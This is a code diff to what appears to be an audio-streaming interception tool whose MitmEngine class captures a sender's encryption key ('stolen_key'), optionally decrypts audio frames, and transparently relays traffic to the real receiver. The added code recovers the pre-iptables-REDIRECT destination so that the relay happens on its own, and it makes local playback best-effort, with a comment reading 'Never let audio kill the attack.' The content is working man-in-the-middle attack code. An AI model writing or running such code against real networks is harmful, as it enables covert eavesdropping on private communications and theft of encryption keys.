@@ -9,6 +9,7 @@ just read/flip these — they never touch audio directly.
 import math
 import queue
 import socket
+import struct
 import threading
 import time
 
@@ -24,6 +25,36 @@ try:
 except Exception as _e:  # pragma: no cover
     SD_OK = False
     SD_ERR = str(_e)
+
+SO_ORIGINAL_DST = 80   # Linux: recover the pre-REDIRECT destination of a socket
+
+
+def _own_ips():
+    """Set of IPs that belong to this machine (so we never relay to ourselves)."""
+    ips = {"127.0.0.1", "0.0.0.0", "::1", ""}
+    try:
+        for info in socket.getaddrinfo(socket.gethostname(), None):
+            ips.add(info[4][0])
+    except Exception:
+        pass
+    try:
+        s = socket.socket(socket.AF_INET, socket.SOCK_DGRAM)
+        s.connect(("8.8.8.8", 80)); ips.add(s.getsockname()[0]); s.close()
+    except Exception:
+        pass
+    return ips
+
+
+def _original_dst(conn):
+    """The (ip, port) the client originally targeted before an iptables REDIRECT,
+    or None if unavailable (a direct connection, or not Linux/NAT)."""
+    try:
+        data = conn.getsockopt(socket.SOL_IP, SO_ORIGINAL_DST, 16)
+        port = struct.unpack("!H", data[2:4])[0]
+        ip = socket.inet_ntoa(data[4:8])
+        return ip, port
+    except Exception:
+        return None
 
 
 def _rms_level(pcm_bytes):
@@ -157,9 +188,12 @@ class _PlaybackMixin:
                                dtype=sp.DTYPE, blocksize=sp.BLOCK, callback=out_cb)
 
     def _play(self, pcm):
-        self.level = _rms_level(pcm)
+        self.level = _rms_level(pcm)      # level metering works even with no speaker
+        q = getattr(self, "_q", None)
+        if q is None:
+            return
         try:
-            self._q.put_nowait(pcm)
+            q.put_nowait(pcm)
         except queue.Full:
             pass
 
@@ -233,6 +267,10 @@ class MitmEngine(_Base, _PlaybackMixin):
         self.stolen_key = ""
         self.cipher_name = ""
         self.sender_ip = ""
+        self.relay_target = ""
+        self.relay_ok = False
+        self.audio_ok = True
+        self.frames_seen = 0
         self._clone_frames = None
 
     def load_clone(self, path):
@@ -259,20 +297,45 @@ class MitmEngine(_Base, _PlaybackMixin):
                     break           # socket closed by stop()
             if conn is None:
                 return
+            self.sender_ip = addr[0]
+
+            # If iptables REDIRECT brought this connection here, recover the REAL
+            # destination the sender aimed at and relay there automatically — the
+            # user then doesn't even have to pick the receiver by hand. Ignore it
+            # if it points back at us (a direct connection) to avoid a loop.
+            od = _original_dst(conn)
+            if od and od[0] not in _own_ips() and not (od[1] == self.listen
+                                                       and od[0] in _own_ips()):
+                self.receiver_ip, self.receiver_port = od[0], od[1]
+
             hs = sp.read_handshake(conn)
             if not hs:
+                self.error = "sender connected but sent no valid handshake"
                 return
             key, cipher = hs["key"], hs["cipher"]
             self.stolen_key = key.hex()
             self.cipher_name = crypto_core.CIPHER_NAMES.get(cipher, "?")
-            self.sender_ip = addr[0]
             self.state = "intercepting"
+
+            # connect onward to the real receiver (so the victim still works)
+            self.relay_target = f"{self.receiver_ip}:{self.receiver_port}"
             try:
                 fwd = socket.create_connection((self.receiver_ip, self.receiver_port), timeout=10)
                 sp.send_handshake(fwd, key, cipher, hs["rate"], hs["channels"])
+                self.relay_ok = True
             except Exception as exc:
-                self.error = f"relay: {exc}"; fwd = None
-            out = self._make_output(); out.start()
+                self.error = (f"intercepted OK, but relay to {self.relay_target} failed "
+                              f"({exc}) — the receiver won't hear audio; pick the real "
+                              f"receiver in Phase ①")
+                fwd = None
+
+            # local playback is BEST-EFFORT: a MITM laptop with no working speaker
+            # must still intercept and relay. Never let audio kill the attack.
+            out = None
+            try:
+                out = self._make_output(); out.start(); self.audio_ok = True
+            except Exception:
+                self.audio_ok = False
 
             # clone streamer thread (paced)
             def clone_streamer():
@@ -292,6 +355,7 @@ class MitmEngine(_Base, _PlaybackMixin):
                 frame = sp.read_frame(conn)
                 if frame is None:
                     break
+                self.frames_seen += 1
                 nonce, tag, ct = frame
                 if self.decrypt:
                     try:
@@ -305,8 +369,13 @@ class MitmEngine(_Base, _PlaybackMixin):
                     try:
                         sp.send_raw_frame(fwd, nonce, tag, ct)
                     except Exception as exc:
-                        self.error = f"relay: {exc}"
-            out.stop(); out.close(); conn.close()
+                        self.error = f"relay dropped: {exc}"
+            if out is not None:
+                try:
+                    out.stop(); out.close()
+                except Exception:
+                    pass
+            conn.close()
             if fwd is not None:
                 sp.end_stream(fwd); fwd.close()
         except Exception as exc:
